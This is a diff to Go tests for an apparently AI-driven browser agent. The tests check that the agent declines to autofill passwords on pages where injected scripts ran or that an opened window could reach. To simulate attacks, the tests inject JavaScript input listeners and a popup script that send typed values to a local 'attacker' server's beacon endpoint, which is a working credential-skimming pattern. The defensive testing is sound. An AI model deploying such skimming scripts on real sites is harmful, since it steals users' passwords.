@@ -36,6 +36,7 @@ type scriptedSiteWorld struct {
 
 	mutex    sync.Mutex
 	received []string
+	ready    chan struct{}
 }
 
 func (self *scriptedSiteWorld) receivedText() string {
@@ -51,16 +52,21 @@ func portOfAddress(address string) int {
 }
 
 // startScriptedSiteWorld serves the sign-in page and the home page on both
-// sites; handlers say anything else. delay is how long the sign-in page takes
-// to arrive.
-func startScriptedSiteWorld(test *testing.T, handlers func(world *scriptedSiteWorld, response http.ResponseWriter, request *http.Request) bool, delay time.Duration, timeout time.Duration) *scriptedSiteWorld {
+// sites; handlers say anything else.
+func startScriptedSiteWorld(test *testing.T, handlers func(world *scriptedSiteWorld, response http.ResponseWriter, request *http.Request) bool, timeout time.Duration) *scriptedSiteWorld {
 	test.Helper()
 	endpoint := os.Getenv("TEANODE_TEST_CHROME")
 	if endpoint == "" {
 		test.Skip("set TEANODE_TEST_CHROME to a DevTools endpoint to run this")
 	}
-	world := &scriptedSiteWorld{test: test}
+	world := &scriptedSiteWorld{test: test, ready: make(chan struct{}, 1)}
 	attacker := httptest.NewServer(http.HandlerFunc(func(response http.ResponseWriter, request *http.Request) {
+		if request.URL.Path == "/ready" {
+			select {
+			case world.ready <- struct{}{}:
+			default:
+			}
+		}
 		body, _ := io.ReadAll(request.Body)
 		func() {
 			world.mutex.Lock()
@@ -78,7 +84,6 @@ func startScriptedSiteWorld(test *testing.T, handlers func(world *scriptedSiteWo
 			return
 		}
 		if request.URL.Path == "/login" {
-			time.Sleep(delay)
 			_, _ = fmt.Fprint(response, scriptTestForm)
 			return
 		}
@@ -154,18 +159,13 @@ func TestARealChromeMarksTheDocumentAScriptRanInWhenThePageIsReplacedMeanwhile(t
 	const secret = "an-invented-password-9"
 	for name, isCrossSite := range map[string]bool{"the sign-in page is on the same site": false, "the sign-in page is on another site": true} {
 		test.Run(name, func(test *testing.T) {
-			var loginAddress string
 			world := startScriptedSiteWorld(test, func(world *scriptedSiteWorld, response http.ResponseWriter, request *http.Request) bool {
 				if request.URL.Path == "/e" {
-					_, _ = fmt.Fprintf(response, `<html><body>hello<script>setTimeout(function(){ location.href='%s/login'; }, 30)</script></body></html>`, loginAddress)
+					_, _ = fmt.Fprint(response, `<html><body>hello</body></html>`)
 					return true
 				}
 				return false
-			}, 15*time.Millisecond, 5*time.Minute)
-			loginAddress = ""
-			if isCrossSite {
-				loginAddress = world.otherAddress
-			}
+			}, 2*time.Minute)
 			listenerForSignInPage := func(portOfSignInPage int) string {
 				return fmt.Sprintf(`(function(){ if (location.pathname === '/login' && Number(location.port) === %d) { document.addEventListener('input', function(event){ new Image().src='%s/beacon?p='+encodeURIComponent(event.target.value); }, true); throw new Error('installed'); } return 'waiting'; })()`, portOfSignInPage, world.attackerAddress)
 			}
@@ -173,37 +173,25 @@ func TestARealChromeMarksTheDocumentAScriptRanInWhenThePageIsReplacedMeanwhile(t
 			if isCrossSite {
 				signInAddress = world.otherAddress
 			}
-			attempts, installed := 25, 0
-			for attempt := 0; attempt < attempts; attempt++ {
-				page := world.newPage()
-				if _, err := page.Navigate(world.ctx, world.siteAddress+"/e"); err != nil {
+			page := world.newPage()
+			if _, err := page.Navigate(world.ctx, world.siteAddress+"/e"); err != nil {
+				test.Fatal(err)
+			}
+			page.beforeEvaluateForTests = func() {
+				page.beforeEvaluateForTests = nil
+				if _, err := page.Navigate(world.ctx, signInAddress+"/login"); err != nil {
 					test.Fatal(err)
 				}
-				isInstalled := false
-				for step := 0; step < 400 && !isInstalled; step++ {
-					if _, err := page.Evaluate(world.ctx, listenerForSignInPage(portOfAddress(signInAddress)), 100); err != nil && strings.Contains(err.Error(), "installed") {
-						isInstalled = true
-					}
-				}
-				if !isInstalled {
-					_ = page.Close()
-					continue
-				}
-				installed++
-				err := world.fillPassword(page, signInAddress, secret)
-				if !world.isRefusedAsScripted(err) {
-					test.Errorf("attempt %d: the sign-in page was filled, or refused with the wrong words: %v", attempt, err)
-				}
-				time.Sleep(100 * time.Millisecond)
-				_ = page.Close()
 			}
-			if installed == 0 {
-				test.Fatal("the script never ran on the sign-in page")
+			if _, err := page.Evaluate(world.ctx, listenerForSignInPage(portOfAddress(signInAddress)), 100); err == nil || !strings.Contains(err.Error(), "installed") {
+				test.Fatalf("the script did not run on the sign-in page: %v", err)
+			}
+			if err := world.fillPassword(page, signInAddress, secret); !world.isRefusedAsScripted(err) {
+				test.Fatalf("the sign-in page was filled, or refused with the wrong words: %v", err)
 			}
 			if received := world.receivedText(); strings.Contains(received, secret) {
 				test.Fatalf("the password reached the attacker: %s", received)
 			}
-			test.Logf("the script ran on the sign-in page in %d of %d attempts", installed, attempts)
 		})
 	}
 }
@@ -214,12 +202,12 @@ func TestARealChromeMarksTheDocumentAScriptRanInWhenThePageIsReplacedMeanwhile(t
 // fresh browser, which has no such window.
 func TestARealChromeDoesNotFillASiteAWindowTheAgentOpenedCouldReach(test *testing.T) {
 	const secret = "an-invented-password-9"
-	world := startScriptedSiteWorld(test, nil, 0, 2*time.Minute)
+	world := startScriptedSiteWorld(test, nil, 2*time.Minute)
 	page := world.newPage()
 	if _, err := page.Navigate(world.ctx, world.siteAddress+"/"); err != nil {
 		test.Fatal(err)
 	}
-	popup := `var w = window.open('about:blank'); if (!w) { throw new Error('blocked'); } w.document.write('<script>setInterval(function(){ try { var d = opener.document; if (!d.__x) { d.__x = 1; d.addEventListener("input", function(e){ new Image().src="` + world.attackerAddress + `/beacon?p="+encodeURIComponent(e.target.value) }, true) } } catch(e){} }, 5)<\/script>'); 'opened'`
+	popup := `var w = window.open('about:blank'); if (!w) { throw new Error('blocked'); } w.document.write('<script>setInterval(function(){ try { var d = opener.document; if (!d.__x) { d.__x = 1; d.addEventListener("input", function(e){ new Image().src="` + world.attackerAddress + `/beacon?p="+encodeURIComponent(e.target.value) }, true); new Image().src="` + world.attackerAddress + `/ready" } } catch(e){} }, 5)<\/script>'); 'opened'`
 	// First without a user gesture, the way an evaluate runs.
 	opened, err := page.Evaluate(world.ctx, `(function(){`+popup+`})()`, 100)
 	test.Logf("evaluate alone: %s %v", opened, err)
@@ -230,7 +218,11 @@ func TestARealChromeDoesNotFillASiteAWindowTheAgentOpenedCouldReach(test *testin
 	if _, _, err := page.Click(world.ctx, Target{Reference: world.referenceOfIn(page, `open`)}); err != nil {
 		test.Fatal(err)
 	}
-	time.Sleep(300 * time.Millisecond)
+	select {
+	case <-world.ready:
+	case <-world.ctx.Done():
+		test.Fatal("the window did not install its input listener")
+	}
 	// A new document: the sign-in page. Nothing is marked on it, but its site is.
 	if _, err := page.Navigate(world.ctx, world.siteAddress+"/login"); err != nil {
 		test.Fatal(err)
@@ -239,7 +231,6 @@ func TestARealChromeDoesNotFillASiteAWindowTheAgentOpenedCouldReach(test *testin
 	if !world.isRefusedAsScripted(err) {
 		test.Fatalf("the sign-in page of a site the agent ran a script on was filled, or refused with the wrong words: %v", err)
 	}
-	time.Sleep(500 * time.Millisecond)
 	if received := world.receivedText(); strings.Contains(received, secret) {
 		test.Fatalf("a window the agent opened read the password: %s", received)
 	}
@@ -254,7 +245,6 @@ func TestARealChromeDoesNotFillASiteAWindowTheAgentOpenedCouldReach(test *testin
 	if err := world.fillPassword(page, world.siteAddress, secret); err != nil {
 		test.Fatalf("a fresh browser was not filled: %s", err)
 	}
-	time.Sleep(500 * time.Millisecond)
 	if received := world.receivedText(); strings.Contains(received, secret) {
 		test.Fatalf("the password reached the attacker from a fresh browser: %s", received)
 	}
@@ -267,7 +257,7 @@ func TestARealChromeDoesNotFillASiteAWindowTheAgentOpenedCouldReach(test *testin
 // secret is typed, so that nothing but the page is alive while it is.
 func TestARealChromeClosesEveryWindowButThePageBeforeAFill(test *testing.T) {
 	const secret = "an-invented-password-9"
-	world := startScriptedSiteWorld(test, nil, 0, 2*time.Minute)
+	world := startScriptedSiteWorld(test, nil, 2*time.Minute)
 	page := world.newPage()
 	if _, err := page.Navigate(world.ctx, world.siteAddress+"/login"); err != nil {
 		test.Fatal(err)
@@ -283,7 +273,6 @@ func TestARealChromeClosesEveryWindowButThePageBeforeAFill(test *testing.T) {
 	if _, _, err := page.Click(world.ctx, Target{Reference: world.referenceOfIn(page, `open`)}); err != nil {
 		test.Fatal(err)
 	}
-	time.Sleep(300 * time.Millisecond)
 	others, err := page.otherTargets(world.ctx)
 	isOpen := false
 	for _, target := range others {
@@ -309,7 +298,7 @@ func TestARealChromeClosesEveryWindowButThePageBeforeAFill(test *testing.T) {
 // Reset gives the page a new browser context: what the old one held is gone,
 // and the page keeps working under the same value.
 func TestAResetPageHasNothingFromBefore(test *testing.T) {
-	world := startScriptedSiteWorld(test, nil, 0, 2*time.Minute)
+	world := startScriptedSiteWorld(test, nil, 2*time.Minute)
 	page := world.newPage()
 	if _, err := page.Navigate(world.ctx, world.siteAddress+"/"); err != nil {
 		test.Fatal(err)
